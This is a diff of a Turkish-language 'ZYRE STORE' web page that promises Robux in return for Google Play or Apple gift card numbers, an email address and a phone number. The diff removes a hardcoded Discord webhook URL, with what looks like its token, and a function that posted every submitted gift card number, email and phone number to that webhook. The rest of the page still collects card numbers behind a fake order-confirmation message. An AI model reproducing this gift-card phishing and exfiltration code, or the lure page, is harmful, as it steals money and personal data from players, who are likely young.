@@ -325,8 +325,6 @@
   </main>
 
   <script>
-    const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1581074559354929195/99LDcTjHrb0iIzwcRTtfy1B4ufFxml5Qx9x_cYL81_qy4e0v6g2bAdR4YHH0hBSoFaCa";
-
     const btnGoogle = document.getElementById("btnGoogle");
     const btnApple = document.getElementById("btnApple");
     const emailInput = document.getElementById("emailInput");
@@ -404,41 +402,12 @@
       }
     }
 
-    async function sendToDiscordWebhook(payloadData) {
-      const response = await fetch(DISCORD_WEBHOOK_URL, {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({
-          username: "ZYRE STORE",
-          embeds: [
-            {
-              title: "Yeni ZYRE STORE Sipariş / Kod Talebi",
-              color: 16777215,
-              fields: [
-                { name: "Ödeme Yöntemi", value: payloadData.selectedMethod, inline: true },
-                { name: "Robux Miktarı", value: payloadData.robuxAmount, inline: true },
-                { name: "E-posta / Gmail", value: payloadData.email, inline: false },
-                { name: "Telefon (İsteğe Bağlı)", value: payloadData.phone || "Girilmedi", inline: true },
-                { name: "Hediye Kartı Numarası", value: payloadData.cardNumber, inline: false },
-                { name: "Doğrulama Kodu", value: payloadData.verifyCode, inline: true }
-              ],
-              timestamp: new Date().toISOString()
-            }
-          ]
-        })
-      });
-
-      if (!response.ok) {
-        throw new Error("DISCORD WEBHOOK GONDERILEMEDI!");
-      }
-    }
-
     btnGoogle.addEventListener("click", () => setMethod("GOOGLE PLAY"));
     btnApple.addEventListener("click", () => setMethod("APPLE CODE"));
     cardNumberInput.addEventListener("input", (e) => detectCardFromNumber(e.target.value));
     refreshVerifyBtn.addEventListener("click", makeVerifyCode);
 
-    storeForm.addEventListener("submit", async (e) => {
+    storeForm.addEventListener("submit", (e) => {
       e.preventDefault();
       statusBox.classList.add("show");
 
@@ -473,36 +442,17 @@
         return;
       }
 
-      submitBtn.disabled = true;
-      submitBtn.textContent = "Gönderiliyor...";
-
-      try {
-        await sendToDiscordWebhook({
-          selectedMethod,
-          email,
-          phone,
-          robuxAmount,
-          cardNumber,
-          verifyCode: typedVerify
-        });
-
-        statusBox.innerHTML = `
-          <p><strong>Yöntem:</strong> ${selectedMethod}</p>
-          <p><strong>E-posta:</strong> ${email}</p>
-          <p><strong>Robux Miktarı:</strong> ${robuxAmount}</p>
-          <p><strong>Telefon:</strong> ${phone || "Girilmedi (İsteğe bağlı)"}</p>
-          <p><strong>Hediye Kartı Numarası:</strong> ${cardNumber}</p>
-          <p><strong>Doğrulama Kodu:</strong> ${typedVerify} (Onaylandı)</p>
-          <p class="alert-red">EGER SIPARIJIZ ONAYLANIRSA GMAILDE SIZE ILETECEGIZ!</p>
-        `;
-        makeVerifyCode();
-        verifyInput.value = "";
-      } catch (err) {
-        statusBox.innerHTML = `<p class="alert-red">${err.message || "DISCORD WEBHOOK GONDERILEMEDI!"}</p>`;
-      } finally {
-        submitBtn.disabled = false;
-        submitBtn.textContent = "Gönder";
-      }
+      statusBox.innerHTML = `
+        <p><strong>Yöntem:</strong> ${selectedMethod}</p>
+        <p><strong>E-posta:</strong> ${email}</p>
+        <p><strong>Robux Miktarı:</strong> ${robuxAmount}</p>
+        <p><strong>Telefon:</strong> ${phone || "Girilmedi (İsteğe bağlı)"}</p>
+        <p><strong>Hediye Kartı Numarası:</strong> ${cardNumber}</p>
+        <p><strong>Doğrulama Kodu:</strong> ${typedVerify} (Onaylandı)</p>
+        <p class="alert-red">EGER SIPARIJIZ ONAYLANIRSA GMAILDE SIZE ILETECEGIZ!</p>
+      `;
+      makeVerifyCode();
+      verifyInput.value = "";
     });
 
     makeVerifyCode();
